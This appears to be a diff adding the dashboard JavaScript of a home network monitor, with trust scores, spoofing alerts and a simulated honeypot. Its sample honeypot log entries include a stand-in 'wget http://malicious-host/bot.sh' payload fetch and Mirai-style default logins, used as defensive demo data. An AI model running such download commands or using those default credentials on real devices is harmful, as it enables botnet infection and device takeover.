+        if (portsEl) {
+          if (dev.ports.length === 0) {
+            portsEl.innerHTML = '<span class="text-[11px] font-mono px-2 py-0.5 rounded bg-slate-100 text-slate-500">No open risk ports</span>';
+          } else {
+            portsEl.innerHTML = dev.ports.map(function (p) {
+              const isRisky = p === 23 || p === 554 || p === 1883;
+              const cls = isRisky
+                ? 'bg-rose-50 text-rose-700 border-rose-200'
+                : 'bg-slate-100 text-slate-700 border-slate-200';
+              return '<span class="text-[11px] font-mono px-1.5 py-0.5 rounded border ' + cls + '">Port ' + p + '</span>';
+            }).join('');
+          }
+        }
+
+        const trustBtn = document.getElementById('inspTrustBtn');
+        if (trustBtn) {
+          trustBtn.textContent = dev.isTrusted ? 'Mark Not Mine' : 'Mark as Mine';
+        }
+
+        // Novelty 1: IoT Trust Score
+        const trustPill = document.getElementById('inspTrustPill');
+        const trustBar = document.getElementById('inspTrustBar');
+        let trustLabelText = 'High Trust';
+        let barColor = 'bg-emerald-500';
+        let pillCls = 'bg-emerald-50 text-emerald-700 border-emerald-200';
+        if (dev.trustScore < 45) {
+          trustLabelText = 'Critical Risk';
+          barColor = 'bg-rose-500';
+          pillCls = 'bg-rose-50 text-rose-700 border-rose-200';
+        } else if (dev.trustScore < 75) {
+          trustLabelText = 'Caution';
+          barColor = 'bg-amber-500';
+          pillCls = 'bg-amber-50 text-amber-700 border-amber-200';
+        }
+        if (trustPill) {
+          trustPill.className = 'text-xs font-mono font-bold px-2 py-0.5 rounded-md border ' + pillCls;
+          trustPill.textContent = dev.trustScore + '/100 · ' + trustLabelText;
+        }
+        if (trustBar) {
+          trustBar.className = 'h-full rounded-full transition-all duration-500 ' + barColor;
+          trustBar.style.width = dev.trustScore + '%';
+        }
+
+        // Novelty 2: Explainable AI (XAI) Breakdown
+        const riskTotal = document.getElementById('inspRiskTotal');
+        const xaiList = document.getElementById('inspXaiList');
+        if (riskTotal) riskTotal.textContent = 'Risk: ' + dev.riskScore + '%';
+        if (xaiList) {
+          xaiList.innerHTML = dev.xaiFactors.map(function (f) {
+            return (
+              '<div>' +
+                '<div class="flex items-center justify-between text-xs mb-1">' +
+                  '<span class="text-slate-700 font-medium">' + escapeHtml(f.label) + '</span>' +
+                  '<span class="font-mono font-semibold text-slate-900">+' + f.weight + '%</span>' +
+                '</div>' +
+                '<div class="w-full h-1.5 bg-slate-100 rounded-full overflow-hidden">' +
+                  '<div class="h-full rounded-full ' + f.color + '" style="width: ' + Math.min(100, f.weight * 2) + '%"></div>' +
+                '</div>' +
+              '</div>'
+            );
+          }).join('');
+        }
+
+        // Novelty 3: MAC-Spoofing & Drift Detection
+        const driftBadge = document.getElementById('inspDriftBadge');
+        const driftText = document.getElementById('inspDriftText');
+        if (driftBadge && driftText) {
+          if (dev.driftAlert) {
+            driftBadge.className = 'px-2 py-0.5 rounded-full text-[11px] font-semibold bg-rose-50 text-rose-700 border border-rose-200';
+            driftBadge.textContent = 'Alert';
+            driftText.textContent = dev.driftReasons.join(' ');
+          } else {
+            driftBadge.className = 'px-2 py-0.5 rounded-full text-[11px] font-semibold bg-emerald-50 text-emerald-700 border border-emerald-200';
+            driftBadge.textContent = 'Safe';
+            driftText.textContent = 'No duplicate MAC addresses, IP shifts, or port fingerprint drift detected.';
+          }
+        }
+
+        // Novelty 4: Blast Radius Predictor
+        const trustedNeighbors = devices.filter(function (d) { return d.isTrusted && d.mac !== dev.mac; });
+        const blastLevel = document.getElementById('inspBlastLevel');
+        const blastList = document.getElementById('inspBlastList');
+        if (blastLevel) {
+          if (dev.status === 'rogue') {
+            blastLevel.className = 'px-2 py-0.5 rounded-full text-[11px] font-semibold bg-rose-50 text-rose-700 border border-rose-200';
+            blastLevel.textContent = 'High Exposure';
+          } else if (dev.status === 'not_mine') {
+            blastLevel.className = 'px-2 py-0.5 rounded-full text-[11px] font-semibold bg-amber-50 text-amber-700 border border-amber-200';
+            blastLevel.textContent = 'Moderate';
+          } else {
+            blastLevel.className = 'px-2 py-0.5 rounded-full text-[11px] font-semibold bg-emerald-50 text-emerald-700 border border-emerald-200';
+            blastLevel.textContent = 'Contained';
+          }
+        }
+        if (blastList) {
+          if (trustedNeighbors.length === 0) {
+            blastList.innerHTML = '<span class="text-xs text-slate-400">No trusted ("Mine") neighbors on subnet.</span>';
+          } else {
+            blastList.innerHTML = trustedNeighbors.map(function (n) {
+              return '<span class="text-[11px] font-mono px-2 py-1 rounded-lg bg-slate-50 border border-slate-200 text-slate-700">' + escapeHtml(n.displayName) + ' (' + escapeHtml(n.ip) + ')</span>';
+            }).join('');
+          }
+        }
+
+        // Novelty 5: Virtual Honeypot Deception
+        const hpStatusBadge = document.getElementById('hpStatusBadge');
+        const hpTotalCount = document.getElementById('hpTotalCount');
+        const hpTabDevice = document.getElementById('hpTabDevice');
+        const hpTabAll = document.getElementById('hpTabAll');
+        const trapBtn = document.getElementById('btnTrapToggle');
+        const logBox = document.getElementById('hpLogBox');
+
+        if (hpStatusBadge) {
+          if (dev.isTrapped) {
+            hpStatusBadge.className = 'px-2 py-0.5 rounded-full text-[10px] font-semibold bg-indigo-50 text-indigo-700 border border-indigo-200';
+            hpStatusBadge.textContent = 'Active Trap';
+          } else if (isLiveMode && liveHoneypotInfo.active) {
+            hpStatusBadge.className = 'px-2 py-0.5 rounded-full text-[10px] font-semibold bg-emerald-50 text-emerald-700 border border-emerald-200';
+            hpStatusBadge.textContent = 'Listening';
+          } else {
+            hpStatusBadge.className = 'px-2 py-0.5 rounded-full text-[10px] font-semibold bg-slate-100 text-slate-600 border border-slate-200';
+            hpStatusBadge.textContent = 'Ready';
+          }
+        }
+
+        // Combine real agent captures + local sandbox captures
+        const allLocal = [];
+        Object.keys(honeypotLogs).forEach(function (m) {
+          (honeypotLogs[m] || []).forEach(function (ev) { allLocal.push(ev); });
+        });
+        const combinedAll = liveHoneypotEvents.concat(allLocal);
+        const deviceOnly = liveHoneypotEvents.filter(function (ev) {
+          return ev.ip === dev.ip;
+        }).concat(honeypotLogs[dev.mac] || []);
+
+        if (hpTotalCount) hpTotalCount.textContent = combinedAll.length;
+        if (hpTabDevice && hpTabAll) {
+          hpTabDevice.className = hpViewMode === 'device'
+            ? 'px-2 py-0.5 rounded text-[10px] font-semibold bg-white text-slate-900 shadow-sm'
+            : 'px-2 py-0.5 rounded text-[10px] font-medium text-slate-600 hover:text-slate-900';
+          hpTabAll.className = hpViewMode === 'all'
+            ? 'px-2 py-0.5 rounded text-[10px] font-semibold bg-white text-slate-900 shadow-sm'
+            : 'px-2 py-0.5 rounded text-[10px] font-medium text-slate-600 hover:text-slate-900';
+        }
+
+        if (trapBtn && logBox) {
+          if (dev.isTrapped) {
+            trapBtn.textContent = 'Release from Honeypot';
+            trapBtn.className = 'flex-1 py-2 px-3 rounded-lg text-xs font-semibold bg-slate-900 hover:bg-slate-800 text-white transition shadow-sm';
+          } else {
+            trapBtn.textContent = 'Trap in Virtual Honeypot';
+            trapBtn.className = 'flex-1 py-2 px-3 rounded-lg text-xs font-semibold bg-indigo-600 hover:bg-indigo-700 text-white transition shadow-sm';
+          }
+
+          const displayEvents = hpViewMode === 'all' ? combinedAll : deviceOnly;
+          if (displayEvents.length === 0) {
+            logBox.innerHTML = '<div class="text-slate-400">Honeypot standby. Click <strong>Trap in Virtual Honeypot</strong> or <strong>Test Probe</strong> to capture forensic activity.</div>';
+          } else {
+            logBox.innerHTML = displayEvents.slice(0, 25).map(function (ev) {
+              let svcCls = 'bg-slate-200 text-slate-700';
+              if (ev.service === 'HTTP') svcCls = 'bg-rose-100 text-rose-700';
+              else if (ev.service === 'TELNET') svcCls = 'bg-amber-100 text-amber-800';
+              else if (ev.service === 'MQTT') svcCls = 'bg-purple-100 text-purple-700';
+              else if (ev.service === 'TRAP') svcCls = 'bg-indigo-100 text-indigo-700';
+              return (
+                '<div class="leading-snug border-b border-slate-200/70 pb-1 last:border-0 last:pb-0">' +
+                  '<span class="text-slate-400">[' + escapeHtml(ev.time) + ']</span> ' +
+                  '<span class="inline-block px-1 py-0.5 rounded text-[9px] font-bold ' + svcCls + '">' + escapeHtml(ev.service) + '</span> ' +
+                  '<span class="font-semibold text-slate-800">' + escapeHtml(ev.ip) + '</span> ' +
+                  '<span class="text-slate-600">' + escapeHtml(ev.detail) + '</span>' +
+                '</div>'
+              );
+            }).join('');
+          }
+        }
+      }
+
+      // -------------------- USER INTERACTIONS --------------------
+      window.sentinelSelect = function (mac) {
+        selectedMac = mac;
+        renderTopologyMap();
+        renderDeviceTable();
+        renderInspector();
+      };
+
+      window.saveDeviceMeta = function () {
+        if (!selectedMac) return;
+        const nickInput = document.getElementById('inspNicknameInput');
+        const noteInput = document.getElementById('inspNoteInput');
+        const nickname = nickInput ? nickInput.value.trim() : '';
+        const note = noteInput ? noteInput.value.trim() : '';
+
+        if (!nickname && !note) {
+          delete customMeta[selectedMac];
+          showToast('Cleared Custom Name', 'Reverted to automatic device label.');
+        } else {
+          customMeta[selectedMac] = { nickname: nickname, note: note };
+          showToast('Saved Device Name', nickname ? ('Renamed to "' + nickname + '".') : 'Saved personal note.');
+        }
+        saveJson(STORAGE_CUSTOM_META, customMeta);
+        lastInspectorInputMac = null;
+        if (nickInput) nickInput.blur();
+        if (noteInput) noteInput.blur();
+        devices = evaluateDevices(devices);
+        renderAll();
+      };
+
+      window.clearDeviceMeta = function () {
+        if (!selectedMac) return;
+        delete customMeta[selectedMac];
+        saveJson(STORAGE_CUSTOM_META, customMeta);
+        lastInspectorInputMac = null;
+        devices = evaluateDevices(devices);
+        renderAll();
+        showToast('Reset Device Name', 'Restored original detected hostname/vendor.');
+      };
+
+      window.sentinelToggleTrust = function (mac) {
+        const idx = trustedMacs.indexOf(mac);
+        if (idx === -1) {
+          trustedMacs.push(mac);
+          const tIdx = trappedMacs.indexOf(mac);
+          if (tIdx !== -1) trappedMacs.splice(tIdx, 1);
+          showToast('Marked as Mine', 'Added ' + mac + ' to your trusted devices.');
+        } else {
+          trustedMacs.splice(idx, 1);
+          showToast('Marked Not Mine', 'Removed ' + mac + ' from your trusted devices.');
+        }
+        saveJson(STORAGE_TRUSTED, trustedMacs);
+        saveJson(STORAGE_TRAPPED, trappedMacs);
+        devices = evaluateDevices(devices);
+        renderAll();
+      };
+
+      window.toggleTrustSelected = function () {
+        if (selectedMac) window.sentinelToggleTrust(selectedMac);
+      };
+
+      window.toggleTrapSelected = function () {
+        if (!selectedMac) return;
+        const dev = devices.find(function (d) { return d.mac === selectedMac; });
+        if (!dev) return;
+
+        const idx = trappedMacs.indexOf(selectedMac);
+        if (idx === -1) {
+          trappedMacs.push(selectedMac);
+          seedHoneypotLogs(dev.mac, dev.ip);
+          showToast('Trapped in Honeypot', dev.ip + ' redirected to virtual decoy sandbox.');
+        } else {
+          trappedMacs.splice(idx, 1);
+          showToast('Released', dev.ip + ' released from virtual honeypot.');
+        }
+        saveJson(STORAGE_TRAPPED, trappedMacs);
+        devices = evaluateDevices(devices);
+        renderAll();
+      };
+
+      window.toggleAutoTrap = function () {
+        const toggle = document.getElementById('autoTrapToggle');
+        autoTrapEnabled = Boolean(toggle && toggle.checked);
+        if (autoTrapEnabled) {
+          devices = evaluateDevices(devices);
+          renderAll();
+          showToast('Auto-Trap Enabled', 'Rogue devices will automatically be routed to the honeypot.');
+        }
+      };
+
+      window.setHpViewMode = function (mode) {
+        hpViewMode = mode === 'all' ? 'all' : 'device';
+        renderInspector();
+      };
+
+      window.sendTestProbe = function () {
+        const dev = devices.find(function (d) { return d.mac === selectedMac; }) || devices[0];
+        if (!dev) return;
+        probeCounter++;
+
+        const samples = [
+          { svc: 'HTTP', msg: 'POST /login — Captured credentials: admin / 123456 (Fake SmartCam)' },
+          { svc: 'TELNET', msg: 'Captured BusyBox login attempt: root / xc3511 (Mirai botnet signature)' },
+          { svc: 'MQTT', msg: 'Unauthorized SUBSCRIBE # attempt on decoy broker :18830' },
+          { svc: 'HTTP', msg: 'GET /cgi-bin/config.xml — Directory traversal probe logged & contained' },
+          { svc: 'TELNET', msg: 'Shell command blocked inside decoy: wget http://malicious-host/bot.sh' }
+        ];
+        const sample = samples[(probeCounter - 1) % samples.length];
+        addLocalHoneypotEvent(dev.mac, sample.svc, dev.ip, sample.msg);
+        renderInspector();
+        showToast('Probe Captured', sample.svc + ' attack payload logged from ' + dev.ip + '.');
+      };
+
+      window.clearHoneypotLogs = async function () {
+        honeypotLogs = {};
+        liveHoneypotEvents = [];
+        if (isLiveMode) {
+          try {
+            await fetch(LOCAL_AGENT_BASE + '/api/honeypot/clear');
+          } catch (e) {
+            // Ignore
+          }
+        }
+        renderInspector();
+        showToast('Logs Cleared', 'Honeypot forensic buffer reset.');
+      };
+
+      window.setFilter = function (filter) {
+        currentFilter = filter;
+        document.querySelectorAll('.filter-btn').forEach(function (btn) {
+          btn.className = 'filter-btn px-3 py-1.5 rounded-md text-xs font-medium text-slate-600 hover:text-slate-900 transition';
+        });
+        const active = document.getElementById('filter-' + filter);
+        if (active) {
+          active.className = 'filter-btn px-3 py-1.5 rounded-md text-xs font-semibold bg-white text-slate-900 shadow-sm transition';
+        }
+        renderDeviceTable();
+      };
+
+      window.setTypeFilter = function (typeKey) {
+        currentTypeFilter = typeKey || 'all';
+        renderDeviceTable();
+      };
+
+      window.overrideSelectedType = function (val) {
+        if (!selectedMac) return;
+        if (val === 'auto') {
+          delete typeOverrides[selectedMac];
+          showToast('Auto-Detect Restored', 'Device type will be classified automatically.');
+        } else {
+          typeOverrides[selectedMac] = val;
+          showToast('Device Type Updated', 'Saved as ' + (DEVICE_TYPES[val] ? DEVICE_TYPES[val].label : val) + '.');
+        }
+        saveJson(STORAGE_TYPE_OVERRIDES, typeOverrides);
+        devices = evaluateDevices(devices);
+        renderAll();
+      };
+
+      window.toggleNotifications = function () {
+        const btn = document.getElementById('btnNotif');
+        const label = document.getElementById('notifLabel');
+        const icon = document.getElementById('notifIcon');
+
+        function setNotifUi(isOn) {
+          if (label) label.textContent = isOn ? 'Notifications: On' : 'Notifications: Off';
+          if (icon) icon.className = isOn ? 'w-4 h-4 text-emerald-600' : 'w-4 h-4 text-slate-400';
+          if (btn) {
+            btn.className = isOn
+              ? 'px-3 py-2 rounded-lg text-xs font-semibold border border-emerald-200 bg-emerald-50 hover:bg-emerald-100 text-emerald-800 transition flex items-center gap-1.5 shadow-sm'
+              : 'px-3 py-2 rounded-lg text-xs font-medium border border-slate-200 bg-white hover:bg-slate-50 text-slate-700 transition flex items-center gap-1.5 shadow-sm';
+          }
+        }
+
+        if (!notificationsEnabled) {
+          notificationsEnabled = true;
+          unlockAudioContext();
+          playChime(true);
+          setNotifUi(true);
+
+          if (!('Notification' in window)) {
+            showToast('Alerts Enabled (Sound + Banner)', 'This browser does not support OS desktop popups.');
+            return;
+          }
+
+          if (Notification.permission === 'granted') {
+            sendDesktopNotification('Sentinel Notifications Active', 'You will be alerted whenever a new device joins your Wi-Fi.', 'sentinel-test');
+            showToast('Notifications Enabled', 'Desktop popups, banner alerts, and chime are active.');
+          } else if (Notification.permission === 'denied') {
+            showToast('Sound & Banner Active', 'OS popups are blocked in browser site settings — allow them for desktop alerts.');
+          } else {
+            try {
+              const permPromise = Notification.requestPermission(function (res) {
+                if (res === 'granted') {
+                  sendDesktopNotification('Sentinel Notifications Active', 'You will be alerted whenever a new device joins your Wi-Fi.', 'sentinel-test');
+                  showToast('Desktop Alerts Allowed', 'Desktop popups, banner alerts, and chime are active.');
+                } else {
+                  showToast('Sound & Banner Active', 'Desktop popups were dismissed; in-app alerts & chime remain active.');
+                }
+              });
+              if (permPromise && typeof permPromise.then === 'function') {
+                permPromise.catch(function () {});
+              }
+            } catch (e) {
+              showToast('Notifications Enabled', 'In-app alert banner and audio chime are active.');
+            }
+          }
+        } else {
+          notificationsEnabled = false;
+          setNotifUi(false);
+          showToast('Notifications Muted', 'Desktop alerts and audio chime paused.');
+        }
+      };
+
+      window.inspectAlertDevice = function () {
+        if (alertDeviceMac) {
+          selectedMac = alertDeviceMac;
+          renderTopologyMap();
+          renderDeviceTable();
+          renderInspector();
+        }
+      };
+
+      window.simulateNewDevice = function () {
+        simCounter++;
+        const now = Date.now() / 1000;
+        const templates = [
+          {
+            ip: '192.168.1.' + (140 + simCounter),
+            mac: '94:65:2D:55:2' + (simCounter % 9) + ':F1',
+            hostname: 'OnePlus-12-Guest',
+            label: 'Unknown Mobile Phone',
+            ports: [],
+            latency_ms: 14.0,
+            first_seen: now,
+            last_seen: now
+          },
+          {
+            ip: '192.168.1.' + (160 + simCounter),
+            mac: '04:5D:4B:77:1' + (simCounter % 9) + ':A2',
+            hostname: 'Sony-Bravia-4K',
+            label: 'Guest Smart TV',
+            ports: [8008, 8009],
+            latency_ms: 9.2,
+            first_seen: now,
+            last_seen: now
+          },
+          {
+            ip: '192.168.1.' + (180 + simCounter),
+            mac: '02:AB:44:91:0' + (simCounter % 9) + ':CC',
+            hostname: 'ipcam-rogue-' + simCounter,
+            label: 'Rogue IoT Camera',
+            ports: [23, 554, 1883],
+            latency_ms: 118.4,
+            first_seen: now,
+            last_seen: now
+          }
+        ];
+        const rawNew = templates[(simCounter - 1) % templates.length];
+        const evaluatedList = evaluateDevices(devices.concat([rawNew]));
+        const added = evaluatedList[evaluatedList.length - 1];
+        devices = evaluatedList;
+        seenMacs.add(added.mac);
+        selectedMac = added.mac;
+        triggerJoinNotification(added);
+        renderAll();
+      };
+
+      window.trustAlertDevice = function () {
+        if (alertDeviceMac) {
+          window.sentinelToggleTrust(alertDeviceMac);
+          dismissAlertBanner();
+        }
+      };
+
+      window.trapAlertDevice = function () {
+        if (alertDeviceMac) {
+          const dev = devices.find(function (d) { return d.mac === alertDeviceMac; });
+          if (dev && trappedMacs.indexOf(dev.mac) === -1) {
+            trappedMacs.push(dev.mac);
+            saveJson(STORAGE_TRAPPED, trappedMacs);
+            seedHoneypotLogs(dev.mac, dev.ip);
+            devices = evaluateDevices(devices);
+            selectedMac = dev.mac;
+            renderAll();
+            showToast('Trapped in Honeypot', dev.ip + ' routed to decoy sandbox.');
+          }
+          dismissAlertBanner();
+        }
+      };
+
+      window.dismissAlertBanner = function () {
+        const banner = document.getElementById('joinAlertBanner');
+        if (banner) banner.classList.add('hidden');
+      };
+
+      // -------------------- MODAL & DOWNLOADS --------------------
+      window.openSetupModal = function () {
+        const modal = document.getElementById('setupModal');
+        if (modal) modal.classList.remove('hidden');
+      };
+
+      window.closeSetupModal = function () {
+        const modal = document.getElementById('setupModal');
+        if (modal) modal.classList.add('hidden');
+      };
+
+      function downloadTextFile(filename, content, mimeType) {
+        const blob = new Blob([content], { type: mimeType || 'text/plain;charset=utf-8' });
+        const url = URL.createObjectURL(blob);
+        const a = document.createElement('a');
+        a.href = url;
+        a.download = filename;
+        document.body.appendChild(a);
+        a.click();
+        document.body.removeChild(a);
+        setTimeout(function () { URL.revokeObjectURL(url); }, 1000);
+      }
+
+      window.downloadAgentPy = function () {
+        const el = document.getElementById('agent-py-source');
+        if (!el) return;
+        const src = el.textContent.trim() + '\n';
+        downloadTextFile('agent.py', src, 'text/x-python');
+        showToast('Downloaded agent.py', 'Save it in the same folder as start_scanner.bat.');
+      };
+
+      window.downloadStartBat = function () {
+        const el = document.getElementById('start-bat-source');
+        if (!el) return;
+        const src = el.textContent.trim().replace(/\n/g, '\r\n') + '\r\n';
+        downloadTextFile('start_scanner.bat', src, 'text/plain');
+        showToast('Downloaded start_scanner.bat', 'Double-click it on Windows to start scanning.');
+      };
+
+      window.exportForensicReport = function () {
+        const dev = devices.find(function (d) { return d.mac === selectedMac; });
+        if (!dev) return;
+        const matchedLive = liveHoneypotEvents.filter(function (ev) { return ev.ip === dev.ip; });
+        const matchedLocal = honeypotLogs[dev.mac] || [];
+        const allDevLogs = matchedLive.concat(matchedLocal);
+        const logLines = allDevLogs.length > 0
+          ? allDevLogs.map(function (ev) { return '[' + ev.time + '] [' + ev.service + '] ' + ev.ip + ' -> ' + ev.detail; })
+          : ['No honeypot logs captured for this device.'];
+        const lines = [
+          '====================================================',
+          'SENTINEL — FORENSIC INCIDENT & RISK REPORT',
+          '====================================================',
+          'Generated:   ' + new Date().toLocaleString(),
+          'Mode:        ' + (isLiveMode ? 'Live Windows Wi-Fi' : 'Demo Mode'),
+          '',
+          '--- DEVICE PROFILE ---',
+          'Display Name: ' + dev.displayName,
+          'Nickname:     ' + (dev.nickname || 'None'),
+          'Note:         ' + (dev.note || 'None'),
+          'Device Type:  ' + dev.deviceTypeMeta.label + ' (' + dev.deviceTypeNote + ')',
+          'Hostname:     ' + (dev.hostname || 'N/A'),
+          'Vendor:       ' + dev.vendor,
+          'IP Address:   ' + dev.ip,
+          'MAC Address:  ' + dev.mac,
+          'Status:       ' + dev.status.toUpperCase(),
+          'Trust Score:  ' + dev.trustScore + '/100',
+          'Risk Score:   ' + dev.riskScore + '%',
+          'Open Ports:   ' + (dev.ports.length ? dev.ports.join(', ') : 'None'),
+          '',
+          '--- EXPLAINABLE AI (XAI) RISK FACTORS ---',
+          dev.xaiFactors.map(function (f) { return ' * +' + f.weight + '% : ' + f.label; }).join('\n'),
+          '',
+          '--- VIRTUAL HONEYPOT LOGS ---',
+          logLines.join('\n'),
+          '===================================================='
+        ];
+        downloadTextFile('sentinel_forensic_' + dev.ip.replace(/\./g, '_') + '.txt', lines.join('\n'), 'text/plain');
+        showToast('Report Exported', 'Downloaded forensic incident report (.txt).');
+      };
+
+      window.pollLocalAgent = pollLocalAgent;
+      window.renderDeviceTable = renderDeviceTable;
+
+      // -------------------- TOAST HELPER --------------------
+      function showToast(title, msg) {
+        const box = document.getElementById('toastBox');
+        if (!box) return;
+        const el = document.createElement('div');
+        el.className = 'pointer-events-auto bg-white border border-slate-200 rounded-xl p-3 shadow-lg animate-slide-down';
+        el.innerHTML =
+          '<div class="text-xs font-bold text-slate-900">' + escapeHtml(title) + '</div>' +
+          '<div class="text-[11px] text-slate-500 mt-0.5">' + escapeHtml(msg) + '</div>';
+        box.appendChild(el);
+        setTimeout(function () {
+          if (el.parentNode) el.parentNode.removeChild(el);
+        }, 3800);
+      }
+
+      // -------------------- INITIALIZE --------------------
+      document.addEventListener('keydown', function (e) {
+        if (e.key === 'Escape') {
+          window.closeSetupModal();
+        }
+      });
+
+      devices = evaluateDevices(getInitialDemoDevices());
+      devices.forEach(function (d) { seenMacs.add(d.mac); });
+      if (devices.length > 0) {
+        selectedMac = devices[devices.length - 1].mac;
+      }
+      renderAll();
+
+      pollLocalAgent(false);
+      setInterval(function () { pollLocalAgent(false); }, 4000);
+    })();
+  </script>
+</body>
+</html>
